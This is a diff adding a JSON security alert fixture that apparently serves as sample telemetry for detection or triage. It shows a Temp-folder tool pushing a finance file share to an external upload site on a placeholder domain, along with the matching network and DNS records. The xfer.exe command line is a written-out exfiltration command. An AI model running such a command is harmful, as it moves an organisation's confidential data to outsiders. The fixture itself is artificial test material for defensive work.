@@ -1,0 +1,77 @@
+{
+ "alert_id": "HOLD5-19",
+ "title": "Transfer tool sent a large volume to a file-sharing site",
+ "source": "NDR",
+ "host": "WS-ACC-41",
+ "description": "A program in Temp copied a file share to an external upload service.",
+ "process_events": [
+  {
+   "timestamp": "2026-12-12T01:15:00Z",
+   "pid": 3360,
+   "ppid": 640,
+   "image": "C:\\Windows\\explorer.exe",
+   "command_line": "C:\\Windows\\Explorer.EXE",
+   "user": "CORP\\rpaulsen"
+  },
+  {
+   "timestamp": "2026-12-12T01:15:20Z",
+   "pid": 4980,
+   "ppid": 3360,
+   "image": "C:\\Windows\\System32\\cmd.exe",
+   "command_line": "cmd.exe",
+   "user": "CORP\\rpaulsen"
+  },
+  {
+   "timestamp": "2026-12-12T01:15:45Z",
+   "pid": 5012,
+   "ppid": 4980,
+   "image": "C:\\Users\\rpaulsen\\AppData\\Local\\Temp\\x\\xfer.exe",
+   "command_line": "C:\\Users\\rpaulsen\\AppData\\Local\\Temp\\x\\xfer.exe push --src \\\\fs02\\finance\\close --dst https://dl.quickshare-box.example/u/9f3k --threads 6",
+   "user": "CORP\\rpaulsen"
+  }
+ ],
+ "network_connections": [
+  {
+   "timestamp": "2026-12-12T01:15:49Z",
+   "pid": 5012,
+   "src_ip": "10.31.8.41",
+   "dst_ip": "203.0.113.149",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 36200000,
+   "bytes_in": 74000,
+   "domain": "dl.quickshare-box.example"
+  },
+  {
+   "timestamp": "2026-12-12T01:17:11Z",
+   "pid": 5012,
+   "src_ip": "10.31.8.41",
+   "dst_ip": "203.0.113.149",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 41700000,
+   "bytes_in": 81000,
+   "domain": "dl.quickshare-box.example"
+  },
+  {
+   "timestamp": "2026-12-12T01:18:48Z",
+   "pid": 5012,
+   "src_ip": "10.31.8.41",
+   "dst_ip": "203.0.113.149",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 29900000,
+   "bytes_in": 66000,
+   "domain": "dl.quickshare-box.example"
+  }
+ ],
+ "dns_queries": [
+  {
+   "timestamp": "2026-12-12T01:15:47Z",
+   "query": "dl.quickshare-box.example",
+   "response_ips": [
+    "203.0.113.149"
+   ]
+  }
+ ]
+}
